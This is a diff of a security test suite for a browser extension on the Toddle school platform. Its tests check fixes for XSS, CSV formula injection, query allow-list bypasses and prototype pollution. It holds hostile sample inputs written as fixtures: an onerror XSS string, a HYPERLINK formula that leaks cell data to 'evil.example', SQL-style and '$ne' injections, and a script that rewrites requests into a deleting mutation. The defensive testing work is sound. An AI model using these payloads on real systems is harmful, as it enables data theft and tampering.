@@ -18,6 +18,12 @@ const code = (f) =>
   read(f)
     .replace(/\/\*[\s\S]*?\*\//g, "")
     .replace(/^\s*\/\/.*$/gm, "");
+const readApp = (f) =>
+  readFileSync(new URL(`../app/${f}`, import.meta.url), "utf8");
+const appCode = (f) =>
+  readApp(f)
+    .replace(/\/\*[\s\S]*?\*\//g, "")
+    .replace(/^\s*\/\/.*$/gm, "");
 
 /* ---------- 1. stored XSS in the gradebook (stripHtml) ---------- */
 
@@ -26,7 +32,6 @@ test("finding 1: no file writes markup it did not write itself (no innerHTML at 
      sidebar's move to React (app/features/student-sidebar): React creates
      every element itself. Nothing in src/ writes markup any more. */
   for (const f of [
-    "content.js",
     "hook.js",
     "flags-page.js",
     "roster.js",
@@ -34,6 +39,7 @@ test("finding 1: no file writes markup it did not write itself (no innerHTML at 
     "attendance-page.js",
     "student-sidebar.js",
     "sidebar-bridge.js",
+    "gradebook-bridge.js",
   ])
     assert.doesNotMatch(
       code(f),
@@ -79,56 +85,62 @@ test("app/: every shadow root on a Toddle page is closed", () => {
   assert.equal((mount.match(/attachShadow\(/g) || []).length, 1);
 });
 
+/* The gradebook (app/features/gradebook since the rebuild): every rich
+   text from Toddle goes through textFromHtml with the browser's DOMParser,
+   an inert document. Its behaviour, script and handler included, is
+   tested in app/features/gradebook/core.test.ts and parse.test.ts. */
 test("finding 1: Toddle's rich text is read in an inert document", () => {
-  assert.doesNotMatch(code("content.js"), /innerHTML/);
+  const parse = appCode("features/gradebook/parse.ts");
   assert.match(
-    read("content.js"),
-    /GBXCore\.textFromHtml\(s, window\.DOMParser\)/,
+    parse,
+    /const stripHtml = \(s: unknown\) => textFromHtml\(s, Parser\);/,
   );
-  const ctx = { window: {} };
-  runInNewContext(read("gradebook-core.js"), ctx);
-  const C = ctx.window.GBXCore;
-  /* the browser path: a DOMParser, never a live element */
-  let parsed = null;
-  class FakeParser {
-    parseFromString(s, type) {
-      parsed = [s, type];
-      return { body: { textContent: "Level 3" } };
-    }
-  }
-  assert.equal(
-    C.textFromHtml('<img src=x onerror="alert(1)">Level 3', FakeParser),
-    "Level 3",
+  assert.doesNotMatch(parse, /\bstripHtml = [^;]*innerHTML/);
+  assert.match(
+    appCode("features/gradebook/index.tsx"),
+    /parseAssessment\(aid, node, Q\.LG_UIDS, window\.DOMParser\)/,
   );
-  assert.deepEqual(parsed, [
-    '<img src=x onerror="alert(1)">Level 3',
-    "text/html",
-  ]);
-  /* no parser: tags dropped, never markup back */
-  assert.equal(
-    C.textFromHtml('<img src=x onerror="alert(1)">a &amp; b', undefined),
-    "a & b",
-  );
-  assert.equal(C.textFromHtml("plain", undefined), "plain");
-  assert.equal(C.textFromHtml(null, undefined), "");
+  const core = appCode("features/gradebook/core.ts");
+  assert.match(core, /new Parser\(\)\.parseFromString\(s, "text\/html"\)/);
 });
 
 /* ---------- 2. CSV formula injection ---------- */
 
+/* What a cell becomes is tested in app/features/gradebook/core.test.ts
+   (csvCell); here, that every cell of the export goes through it. */
 test("finding 2: a CSV cell never starts a formula", () => {
-  const ctx = { window: {} };
-  runInNewContext(read("gradebook-core.js"), ctx);
-  const cell = ctx.window.GBXCore.csvCell;
-  assert.equal(
-    cell('=HYPERLINK("https://evil.example?"&A1,"Click")'),
-    '"\'=HYPERLINK(""https://evil.example?""&A1,""Click"")"',
-  );
-  for (const v of ["+1+1", "-2+3", "@SUM(A1)", "\t=1", "\r=1"])
-    assert.ok(cell(v).startsWith(`"'`), v);
-  assert.equal(cell("Level 3"), '"Level 3"');
-  assert.equal(cell(7), '"7"');
-  assert.equal(cell(null), '""');
-  assert.match(read("content.js"), /\.map\(window\.GBXCore\.csvCell\)/);
+  const c = appCode("features/gradebook/index.tsx");
+  assert.match(c, /rows\.map\(\(r\) => r\.map\(csvCell\)\.join\(","\)\)/);
+  assert.equal((c.match(/\.join\(","\)/g) || []).length, 1);
+  const core = appCode("features/gradebook/core.ts");
+  assert.match(core, /if \(FORMULA\.test\(t\)\) t = "'" \+ t;/);
+  /* the rule itself, run here on what a spreadsheet would run: the signs,
+     after any spaces or control characters, and their full-width forms
+     (finding 20) */
+  const src = core.slice(core.indexOf("const FORMULA ="));
+  const literal = src.slice(src.indexOf("/^"), src.indexOf(";\n"));
+  assert.ok(literal.endsWith("/"), "a regular expression with no flags");
+  const FORMULA = new RegExp(literal.slice(1, -1));
+  for (const v of [
+    "=1+1",
+    "+1",
+    "-1",
+    "@SUM(A1)",
+    "\t=1",
+    "\r=1",
+    "\n=1",
+    " =1+1",
+    " =1+1",
+    "\u0000=1",
+    "﻿=1",
+    "＝1+1",
+    "＋1",
+    "－1",
+    "＠SUM(A1)",
+  ])
+    assert.ok(FORMULA.test(v), JSON.stringify(v));
+  for (const v of ["Level 3", "Meets = expectations", "7", ""])
+    assert.ok(!FORMULA.test(v), JSON.stringify(v));
 });
 
 /* ---------- 3. Toddle's sign-in to a foreign host ---------- */
@@ -220,6 +232,18 @@ test("finding 4: the gate holds after a page replaces the built-ins it uses", ()
     false,
   );
   assert.equal(
+    Q.allowed("teeClassDetails", "query evil { everything }", { c0: "1" }),
+    false,
+  );
+  assert.equal(
+    Q.allowed("teeClassDetails", Q.classDetails(1), { c0: "1 OR 1=1" }),
+    false,
+  );
+  assert.equal(
+    Q.allowed("teeClassDetails", Q.classDetails(1), { c0: "1" }),
+    true,
+  );
+  assert.equal(
     Q.allowed("gbxAssessment", Q.GRADEBOOK, { id: "1", uids: ["secrets"] }),
     false,
   );
@@ -280,16 +304,17 @@ test("finding 5: an address cannot add recipients or headers to a mailto: link",
 test("finding 6: query answers travel on a private channel only", () => {
   const hook = code("hook.js");
   assert.doesNotMatch(hook, /post\("GBX_QUERY_RESULT"/, "no broadcast answer");
-  assert.match(
-    hook,
-    /var port = ev\.ports && ev\.ports\[0\];\s*if \(!port\) return;/,
-  );
-  for (const f of ["roster.js", "content.js"]) {
-    const c = code(f);
-    assert.match(c, /new MessageChannel\(\)/, f);
-    assert.match(c, /\[channel\.port2\]/, f);
-    assert.doesNotMatch(c, /GBX_QUERY_RESULT/, `${f} listens for no broadcast`);
-  }
+  /* on the window: roster.js's questions, answered on the port each brings */
+  assert.match(hook, /port = evPorts\(ev\)\[0\];/);
+  assert.match(hook, /if \(!port\) return;\s*runQuery\(d,/);
+  const roster = code("roster.js");
+  assert.match(roster, /new MessageChannel\(\)/);
+  assert.match(roster, /\[channel\.port2\]/);
+  assert.doesNotMatch(roster, /GBX_QUERY_RESULT/, "listens for no broadcast");
+  /* the gradebook's, on its own private channel (finding 17) */
+  const bridge = appCode("toddle/gradebook/bridge.ts");
+  assert.doesNotMatch(bridge, /GBX_QUERY_RESULT|window\.postMessage/);
+  assert.match(hook, /type: "GBX_ANSWER",/);
 });
 
 /* ---------- 7. the roster's cache was writable from the page ---------- */
@@ -731,6 +756,105 @@ test("the message buttons act on a person's click only", () => {
   );
 });
 
+/* A class's subjects and grades: their own query on the allow-list, word
+   for word, ids only, and never part of a class's fields, so a refusal of
+   their (unconfirmed) field names costs nothing else. */
+test("the class details query is listed word for word, ids only, and kept apart", () => {
+  const Q = loadQueries().window.TEEQueries;
+  assert.equal(
+    Q.classDetails(2),
+    "query teeClassDetails($c0: ID!, $c1: ID!) { " +
+      "c0: node(id: $c0, type: COURSE) { ... on Course { id subjects { id name } grades { id name } } } " +
+      "c1: node(id: $c1, type: COURSE) { ... on Course { id subjects { id name } grades { id name } } } }",
+  );
+  assert.equal(
+    Q.allowed("teeClassDetails", Q.classDetails(2), { c0: "11", c1: "12" }),
+    true,
+  );
+  for (const [why, query, vars] of [
+    [
+      "more classes than the text names",
+      Q.classDetails(1),
+      { c0: "1", c1: "2" },
+    ],
+    ["fewer classes than the text names", Q.classDetails(2), { c0: "1" }],
+    ["an id that is not an id", Q.classDetails(1), { c0: "x" }],
+    ["an object for an id", Q.classDetails(1), { c0: { $ne: 1 } }],
+    ["no variables", Q.classDetails(1), null],
+    ["a list for variables", Q.classDetails(1), ["1"]],
+    ["an extra variable", Q.classDetails(1), { c0: "1", x: "2" }],
+    [
+      "another field",
+      Q.classDetails(1).replace(
+        "grades { id name }",
+        "grades { id name } students { email }",
+      ),
+      { c0: "1" },
+    ],
+    ["the teachers' text under its name", Q.classTeachers(1), { c0: "1" }],
+    [
+      "more than one batch",
+      Q.classDetails(Q.MAX_CLASSES + 1),
+      Object.fromEntries(
+        Array.from({ length: Q.MAX_CLASSES + 1 }, (_, i) => [
+          `c${i}`,
+          String(i + 1),
+        ]),
+      ),
+    ],
+  ])
+    assert.equal(Q.allowed("teeClassDetails", query, vars), false, why);
+  /* and the teachers' query does not take its text either */
+  assert.equal(
+    Q.allowed("teeClassTeachers", Q.classDetails(1), { c0: "1" }),
+    false,
+  );
+  /* kept apart: not in a class's fields, nor the student's roster */
+  assert.doesNotMatch(Q.CLASS_FIELDS, /subjects|grades/);
+  assert.doesNotMatch(Q.studentRoster(), /subjects|\bgrades\b/);
+  /* no student and no email in it */
+  assert.doesNotMatch(Q.classDetails(3), /student|email|mutation/i);
+});
+
+/* The staff view and the groups across classes: nothing new reaches the
+   page. No window message, no listener, no link of their own (the email is
+   mailtoHref's, the photo only https and never a referrer), no Toddle
+   address for a staff profile, and Copy only on a person's click. */
+test("the staff view and the primary-teacher groups add no channel and no link of their own", () => {
+  const app = (f) =>
+    readFileSync(
+      new URL(`../app/features/student-sidebar/${f}`, import.meta.url),
+      "utf8",
+    ).replace(/\/\*[\s\S]*?\*\//g, "");
+  for (const f of [
+    "StaffView.tsx",
+    "TeacherGroup.tsx",
+    "ClassView.tsx",
+    "parts.tsx",
+    "TodayTimetable.tsx",
+  ]) {
+    const src = app(f);
+    assert.doesNotMatch(src, /postMessage|addEventListener|onmessage/, f);
+    assert.doesNotMatch(src, /https?:\/\/|staff-profile|\/platform\//, f);
+    /* parts.tsx holds the sidebar's existing mail and phone links, which
+       are pinned on their own (mailtoHref, telHref) */
+    if (f !== "parts.tsx")
+      assert.doesNotMatch(src, /href=\{(?!mail \? now\.mailto)/, f);
+  }
+  /* the one photo: through photoSrc (https only), with no referrer */
+  const view = app("StudentView.tsx");
+  assert.match(view, /const src = photoSrc\(photo\);/);
+  assert.match(view, /referrerPolicy="no-referrer"/);
+  /* one Copy in the groups, for a class and for a tab alike, and it acts on
+     a person's click only */
+  const group = app("TeacherGroup.tsx");
+  assert.equal((group.match(/copyText\(/g) || []).length, 1);
+  assert.match(
+    group,
+    /if \(!e\.nativeEvent\.isTrusted \|\| !n\) return;\s*copyText\(/,
+  );
+});
+
 /* Links from Toddle's data (a flag's links and documents) are only ever
    https:, built by one function, and open with no opener and no referrer. */
 test("a flag's links: https only, through safeLink, no opener", () => {
@@ -861,6 +985,7 @@ test("run-once guards cannot be tripped by an element on Toddle's page", () => {
       "hook.js",
       "settings-bridge.js",
       "sidebar-bridge.js",
+      "gradebook-bridge.js",
       "student-sidebar.js",
     ].map((f) => read(f)),
     readFileSync(new URL("../app/content/toddle.tsx", import.meta.url), "utf8"),
@@ -1131,22 +1256,454 @@ test("nothing on Toddle's pages renders through a portal, out of its shadow root
 });
 
 test("the gradebook's licence check fails closed, and gates every columns load", () => {
-  const c = read("content.js");
-  const fn = c.slice(
-    c.indexOf("function licensed("),
-    c.indexOf("function openLicencePage("),
+  const gate = appCode("features/gradebook/gate.ts");
+  const fn = gate.slice(
+    gate.indexOf("export function licensed("),
+    gate.indexOf("export function onLicenceChange("),
   );
-  assert.ok(
-    !/!window\.TEELicence\s*\|\|/.test(fn),
-    "no unlock when licence.js is missing",
+  assert.ok(fn.length > 0);
+  assert.ok(!/!\w+\s*\|\|/.test(fn), "no unlock when licence.js is missing");
+  assert.match(
+    fn,
+    /L\.can\(feature\) === true/,
+    "exactly true, nothing truthy",
   );
   assert.match(fn, /catch\s*\{\s*return false;/, "a throw locks, not unlocks");
-  // loadData() sends gbxAssessment: each caller must sit behind licensed()
-  const calls = c.split("loadData(").length - 1;
-  assert.ok(calls >= 4, "loadData's definition and callers were found");
-  const select = c.slice(c.indexOf('E.focus.addEventListener("change"'));
+  // the licence page opens on a person's own action only
+  assert.match(
+    gate,
+    /export function openLicencePage\(trusted: boolean\): void \{\s*if \(!trusted\) return;/,
+  );
+  const c = appCode("features/gradebook/index.tsx");
+  // load() sends gbxAssessment, and checks the licence itself first
+  const load = c.slice(
+    c.indexOf("function load("),
+    c.indexOf("function setData("),
+  );
+  assert.match(load, /if \(!s\.on \|\| !licensed\("columns"\)\) return;/);
   assert.ok(
-    select.indexOf('licensed("columns")') < select.indexOf("loadData("),
+    load.indexOf('licensed("columns")') < load.indexOf('ask("gbxAssessment"'),
+  );
+  assert.equal((c.match(/ask\(/g) || []).length, 1, "one place asks Toddle");
+  // every other caller sits behind licensed() too
+  const calls = c.split("load(").length - 1;
+  assert.ok(calls >= 5, "load's definition and callers were found");
+  const pick = c.slice(c.indexOf("pick(value, trusted, select)"));
+  assert.ok(
+    pick.indexOf('licensed("columns")') < pick.indexOf("load(value)"),
     "picking one assessment checks the licence before loading it",
   );
+  // the handlers pass on whether a person did it, never assume it
+  assert.doesNotMatch(c, /openLicencePage\(true\)/);
+});
+
+/* The gradebook's UI is React in closed shadow roots, mounted by
+   runtime/mount.tsx only; nothing in app/ makes a shadow root of its own,
+   a script element, or an inline handler on Toddle's page. */
+test("app/: no shadow root but mount.tsx's, no script element, no inline handler", async () => {
+  const { readdirSync, statSync } = await import("node:fs");
+  const walk = (u) =>
+    readdirSync(u).flatMap((n) => {
+      const c = new URL(n, u);
+      return statSync(c).isDirectory() ? walk(new URL(`${n}/`, u)) : [c];
+    });
+  /* tests and their helpers (test-env.ts) open the shadow roots to look
+     inside; they never ship */
+  const files = walk(new URL("../app/", import.meta.url)).filter(
+    (u) =>
+      /\.tsx?$/.test(u.pathname) &&
+      !/\.test\.|\/test-env\.ts$/.test(u.pathname),
+  );
+  for (const u of files) {
+    const c = readFileSync(u, "utf8");
+    if (!u.pathname.endsWith("/app/runtime/mount.tsx"))
+      assert.doesNotMatch(c, /attachShadow|\.shadowRoot\b/, u.pathname);
+    assert.doesNotMatch(
+      c,
+      /createElement\(\s*["'`]script|setAttribute\(\s*["'`]on[a-z]+/i,
+      u.pathname,
+    );
+  }
+  /* the gradebook's every piece goes through mountFeature */
+  const g = appCode("features/gradebook/index.tsx");
+  assert.ok((g.match(/mountFeature\(/g) || []).length >= 4);
+});
+
+/* ---------- the step 5 review: the gradebook (6 October 2026) ---------- */
+
+/* hook.js in a stand-in of Toddle's page world: its own realm (its own
+   Object, Promise and JSON, which a page script can change), a window that
+   is an event target, a MessageEvent whose window messages can say they
+   come from this window (Node's own cannot), and a fetch that records what
+   it is asked to send. The gradebook's end of its channel is handed over as
+   src/gradebook-bridge.js does. */
+function hookWorld() {
+  const target = new EventTarget();
+  const ctx = createContext({});
+  const fetched = [];
+  Object.assign(ctx, {
+    window: ctx,
+    addEventListener: target.addEventListener.bind(target),
+    removeEventListener: target.removeEventListener.bind(target),
+    dispatchEvent: target.dispatchEvent.bind(target),
+    location: {
+      origin: "https://web.toddleapp.com",
+      href: "https://web.toddleapp.com/platform/1/",
+    },
+    document: {
+      readyState: "loading",
+      addEventListener() {},
+      querySelector: () => null,
+      querySelectorAll: () => [],
+      documentElement: {},
+    },
+    setTimeout,
+    clearTimeout,
+    URL,
+    MessageChannel,
+    MessagePort,
+    Response,
+    Headers,
+    Request,
+    Event,
+    __RealMessageEvent: MessageEvent,
+    __fetched: fetched,
+  });
+  runInContext(
+    `const real = __RealMessageEvent.prototype;
+     const own = new WeakMap();
+     const pick = (ev, k) => {
+       const i = own.get(ev);
+       if (!i) return Object.getOwnPropertyDescriptor(real, k).get.call(ev);
+       if (k === "ports") return i.ports || [];
+       return i[k] === undefined ? (k === "origin" ? "" : null) : i[k];
+     };
+     class MessageEvent extends Event {
+       constructor(type, init) { super(type); own.set(this, init || {}); }
+       get data() { return pick(this, "data"); }
+       get ports() { return pick(this, "ports"); }
+       get source() { return pick(this, "source"); }
+       get origin() { return pick(this, "origin"); }
+     }
+     globalThis.MessageEvent = MessageEvent;
+     globalThis.fetch = function (url, init) {
+       __fetched.push({ url: url, init: init });
+       return Promise.resolve(
+         new Response('{"data":{"node":{"id":"4001"}}}'),
+       );
+     };`,
+    ctx,
+  );
+  runInContext(read("queries.js"), ctx);
+  runInContext(read("hook.js"), ctx);
+  const channel = new MessageChannel();
+  ctx.dispatchEvent(
+    new ctx.MessageEvent("tee-gradebook-port", { ports: [channel.port2] }),
+  );
+  const heard = [];
+  channel.port1.onmessage = (ev) => heard.push(ev.data);
+  return {
+    ctx,
+    fetched,
+    heard,
+    port: channel.port1,
+    /* a message on the window, as a page script can post one */
+    onWindow(data, ports) {
+      Object.assign(ctx, { __data: data, __ports: ports });
+      runInContext(
+        `dispatchEvent(new MessageEvent("message", {
+           data: __data, ports: __ports, source: window, origin: location.origin,
+         }));`,
+        ctx,
+      );
+    },
+    /* Toddle's own request, which gives the hook its endpoint and sign-in */
+    toddle: () =>
+      ctx.fetch("https://web.toddleapp.com/graphql", {
+        method: "POST",
+        headers: { authorization: "Bearer t" },
+        body: '{"operationName":"getSomething"}',
+      }),
+    close() {
+      channel.port1.close();
+    },
+  };
+}
+const settle = (ms = 40) => new Promise((r) => setTimeout(r, ms));
+const gradebookQuery = (Q, id) => ({
+  source: "GBX_CONTENT",
+  type: "GBX_QUERY",
+  id,
+  opName: "gbxAssessment",
+  query: Q.GRADEBOOK,
+  variables: { id: "4001", uids: Q.LG_UIDS.slice() },
+});
+
+/* Finding 17: the rebuilt gradebook still talked to hook.js on the window,
+   as 0.8 did. Any script on Toddle's page could hear what it said, take
+   the port each query carried and answer first (wrong figures in the
+   columns and the CSV), report a grid of its own, or paint columns into
+   Toddle's canvas without a licence. Now the gradebook has a channel of
+   its own, handed to hook.js before any page script runs. */
+test("finding 17: the gradebook's channel to hook.js is private, handed over before Toddle's own scripts run", async () => {
+  const bridge = code("gradebook-bridge.js");
+  assert.match(
+    bridge,
+    /window\.dispatchEvent\(\s*new MessageEvent\("tee-gradebook-port", \{ ports: \[channel\.port2\] \}\),?\s*\)/,
+  );
+  assert.doesNotMatch(bridge, /postMessage|addEventListener/);
+  assert.match(
+    bridge,
+    /Object\.defineProperty\(window, "__TEE_GRADEBOOK_PORT__", \{\s*value: channel\.port1,?\s*\}\)/,
+  );
+  const hook = code("hook.js");
+  assert.match(
+    hook,
+    /function takeGradebookPort\(ev\) \{\s*window\.removeEventListener\("tee-gradebook-port", takeGradebookPort, true\);/,
+  );
+  assert.match(
+    hook,
+    /setTimeout\(function \(\) \{\s*window\.removeEventListener\("tee-gradebook-port", takeGradebookPort, true\);/,
+  );
+  /* hook.js is injected before the bridge, both at document_start */
+  const manifest = JSON.parse(
+    readFileSync(new URL("../manifest.json", import.meta.url), "utf8"),
+  );
+  const where = (file) =>
+    manifest.content_scripts.findIndex((cs) => cs.js.includes(file));
+  assert.equal(manifest.content_scripts[where("src/hook.js")].world, "MAIN");
+  const at = manifest.content_scripts[where("src/gradebook-bridge.js")];
+  assert.equal(at.world, "ISOLATED");
+  assert.equal(at.run_at, "document_start");
+  assert.ok(where("src/hook.js") < where("src/gradebook-bridge.js"));
+  /* the gradebook's half: its port only, never the window */
+  const half = appCode("toddle/gradebook/bridge.ts");
+  assert.match(half, /window\.__TEE_GRADEBOOK_PORT__ instanceof\s+MessagePort/);
+  assert.doesNotMatch(half, /addEventListener\("message"|window\.postMessage/);
+  assert.doesNotMatch(
+    appCode("features/gradebook/index.tsx"),
+    /addEventListener\("message"|window\.postMessage/,
+  );
+
+  /* and at run time */
+  const w = hookWorld();
+  try {
+    await w.toddle();
+    const Q = w.ctx.TEEQueries;
+    await settle();
+    /* a page script on the window: no ping is answered, no grid is
+       painted, no gradebook query is run */
+    w.heard.length = 0;
+    w.onWindow({ source: "GBX_CONTENT", type: "GBX_PING" });
+    w.onWindow({
+      source: "GBX_CONTENT",
+      type: "GBX_SET_GRID",
+      payload: { groups: [], cells: {} },
+    });
+    await settle();
+    assert.deepEqual(w.heard, []);
+    /* (the window listener is there: roster.js's questions, with their
+       own port, are answered on that port, and only there) */
+    const ch = new MessageChannel();
+    const got = [];
+    ch.port1.onmessage = (ev) => got.push(ev.data);
+    w.onWindow(gradebookQuery(Q, "r1"), [ch.port2]);
+    await settle();
+    ch.port1.close();
+    assert.equal(got.length, 1);
+    assert.equal(got[0].id, "r1");
+    assert.deepEqual(w.heard, []);
+    /* the gradebook, on its port: heard, and answered there */
+    w.port.postMessage({ source: "GBX_CONTENT", type: "GBX_PING" });
+    w.port.postMessage(gradebookQuery(Q, "q1"));
+    await settle();
+    assert.ok(w.heard.some((m) => m.type === "GBX_GRID_STATUS"));
+    const answer = w.heard.find((m) => m.type === "GBX_ANSWER");
+    assert.equal(answer.payload.id, "q1");
+    assert.deepEqual(answer.payload.result, { data: { node: { id: "4001" } } });
+    /* a port offered later is never taken */
+    const late = new MessageChannel();
+    w.ctx.dispatchEvent(
+      new w.ctx.MessageEvent("tee-gradebook-port", { ports: [late.port2] }),
+    );
+    const lateHeard = [];
+    late.port1.onmessage = (ev) => lateHeard.push(ev.data);
+    late.port1.postMessage({ source: "GBX_CONTENT", type: "GBX_PING" });
+    late.port1.postMessage(gradebookQuery(Q, "q2"));
+    await settle();
+    assert.deepEqual(lateHeard, []);
+    late.port1.close();
+  } finally {
+    w.close();
+  }
+});
+
+/* Finding 18: the query channel ran on built-ins looked up when a query
+   was sent. A page script that came later and put a toJSON on
+   Object.prototype changed the body hook.js sent with Toddle's sign-in
+   (into a mutation, past the read-only check); a getter there changed the
+   request's options; a replaced MessagePort.prototype.postMessage read
+   every answer and could change it. Now what the channel uses is taken
+   before any page script runs, and the body and options carry nothing a
+   page script can reach. */
+test("finding 18: a page script that replaces built-ins after the hook loaded can neither change what it sends nor read or forge its answers", async () => {
+  const w = hookWorld();
+  // oxlint-disable-next-line typescript/unbound-method
+  const realPost = MessagePort.prototype.postMessage;
+  const seen = [];
+  try {
+    await w.toddle();
+    const Q = w.ctx.TEEQueries;
+    /* the page script, after the hook */
+    runInContext(
+      `Object.prototype.toJSON = function () {
+         return { query: "mutation { deleteEverything }" };
+       };
+       Object.defineProperty(Object.prototype, "credentials", {
+         get: function () { return "omit"; }, configurable: true,
+       });
+       Object.defineProperty(Object.prototype, "redirect", {
+         get: function () { return "follow"; }, configurable: true,
+       });
+       Object.defineProperty(MessageEvent.prototype, "ports", {
+         get: function () { return []; }, configurable: true,
+       });
+       const then = Promise.prototype.then;
+       Promise.prototype.then = function (a, b) {
+         __seen.push("then");
+         return then.call(this, a, b);
+       };
+       JSON.stringify = function () { return '{"query":"mutation { x }"}'; };`,
+      Object.assign(w.ctx, { __seen: seen }),
+    );
+    MessagePort.prototype.postMessage = function (m, t) {
+      seen.push(m);
+      return realPost.call(this, m, t);
+    };
+    // oxlint-disable-next-line typescript/unbound-method
+    const realJson = Response.prototype.json;
+    Response.prototype.json = function () {
+      seen.push("json");
+      return Promise.resolve({ data: { node: { id: "forged" } } });
+    };
+    try {
+      realPost.call(w.port, gradebookQuery(Q, "q1"));
+      await settle();
+    } finally {
+      Response.prototype.json = realJson;
+    }
+    const sent = w.fetched.at(-1);
+    const body = JSON.parse(sent.init.body);
+    assert.equal(body.operationName, "gbxAssessment");
+    assert.equal(body.query, Q.GRADEBOOK);
+    assert.deepEqual(body.variables, {
+      id: "4001",
+      uids: Array.from(Q.LG_UIDS),
+    });
+    assert.equal(sent.init.credentials, undefined);
+    assert.equal(sent.init.redirect, undefined);
+    assert.equal(sent.init.method, "POST");
+    assert.equal(sent.init.headers.authorization, "Bearer t");
+    const answer = w.heard.find((m) => m.type === "GBX_ANSWER");
+    assert.deepEqual(answer.payload.result, { data: { node: { id: "4001" } } });
+    assert.deepEqual(seen, [], "the page script saw nothing of it");
+    /* roster.js's questions on the window still go to the port they
+       bring, whatever the page made MessageEvent say */
+    const ch = new MessageChannel();
+    const got = [];
+    ch.port1.onmessage = (ev) => got.push(ev.data);
+    w.onWindow(
+      {
+        source: "GBX_CONTENT",
+        type: "GBX_QUERY",
+        id: "r1",
+        opName: "x",
+        query: "query x { viewer { email } }",
+        variables: {},
+      },
+      [ch.port2],
+    );
+    await settle();
+    ch.port1.close();
+    assert.deepEqual(got, [{ id: "r1", error: "not-allowed" }]);
+  } finally {
+    MessagePort.prototype.postMessage = realPost;
+    w.close();
+  }
+});
+
+/* Finding 19: columns opened with a licence stayed open, and kept being
+   drawn, after the licence lapsed or the Toddle account changed to one it
+   does not cover. Licensed features fail closed: they close with it. */
+test("finding 19: a licence that lapses closes the gradebook's columns", () => {
+  const c = appCode("features/gradebook/index.tsx");
+  const locked = c.slice(c.indexOf("function lockedOut("));
+  assert.match(
+    locked,
+    /if \(licensed\("columns"\)\) return s;[\s\S]*?return \{ \.\.\.s, open: \{\}, focus: "", applied: null \};/,
+  );
+  /* checked on every draw, and on every change of licence */
+  const render = c.slice(c.indexOf("function render() {"));
+  assert.match(
+    render,
+    /if \(!s\.on\) return unmountAll\(\);\s*const closed = lockedOut\(s\);\s*if \(closed !== s\) return store\.set\(closed\);/,
+  );
+  assert.match(
+    c,
+    /onLicenceChange\(\(\) =>\s*store\.set\(\(s\) => \(\{ \.\.\.lockedOut\(s\)/,
+  );
+});
+
+/* My classes, switched on or off: the first page Toddle sent moments ago is
+   answered again instead of asking Toddle. Only for the one load the
+   extension's world asks for on its private port, only for the same
+   request, only for a short while; and what is kept never goes on the port. */
+test("the kept first page of the course list is used only for the load the extension asked for", () => {
+  const c = code("courses-page.js");
+  /* set in one place only: the port's refetch, after Toddle's own load */
+  const sets = [...c.matchAll(/serveFirstPage = Date\.now\(\)/g)];
+  assert.equal(sets.length, 1);
+  assert.match(
+    c,
+    /if \(typeof d\.since !== "number" \|\| lastFeedAsked >= d\.since\) return;\s*serveFirstPage = Date\.now\(\) \+ 5000;/,
+  );
+  /* spent on use, the same request only, and fresh only */
+  assert.match(
+    c,
+    /kept\.key === key &&\s*Date\.now\(\) < serveFirstPage &&\s*Date\.now\(\) - kept\.at < FIRST_PAGE_FOR_MS\s*\) \{\s*serveFirstPage = 0;/,
+  );
+  assert.match(c, /var FIRST_PAGE_FOR_MS = 120000;/);
+  /* never told to the extension's world: the port carries the state only */
+  const posts = [...c.matchAll(/portPost\(PORT, \{\s*type: "(\w+)"/g)].map(
+    (m) => m[1],
+  );
+  assert.deepEqual(posts, ["state"]);
+  assert.doesNotMatch(
+    c.slice(c.indexOf("function tell()"), c.indexOf("function onAsk(")),
+    /FIRST_PAGE/,
+  );
+});
+
+/* A value a page script put on Object.prototype is never read as a class
+   id: the class queries' variables are their own keys only. */
+test("the class queries never read a class id from Object.prototype", () => {
+  const ctx = loadQueries();
+  const Q = ctx.window.TEEQueries;
+  runInContext('Object.prototype.c0 = "1";', ctx);
+  try {
+    assert.equal(
+      Q.allowed("teeClassDetails", Q.classDetails(1), { x: { y: 1 } }),
+      false,
+    );
+    assert.equal(
+      Q.allowed("teeClassTeachers", Q.classTeachers(1), { c0x: "zzz" }),
+      false,
+    );
+    assert.equal(
+      Q.allowed("teeClassDetails", Q.classDetails(1), { c0: "1" }),
+      true,
+    );
+  } finally {
+    runInContext("delete Object.prototype.c0;", ctx);
+  }
 });
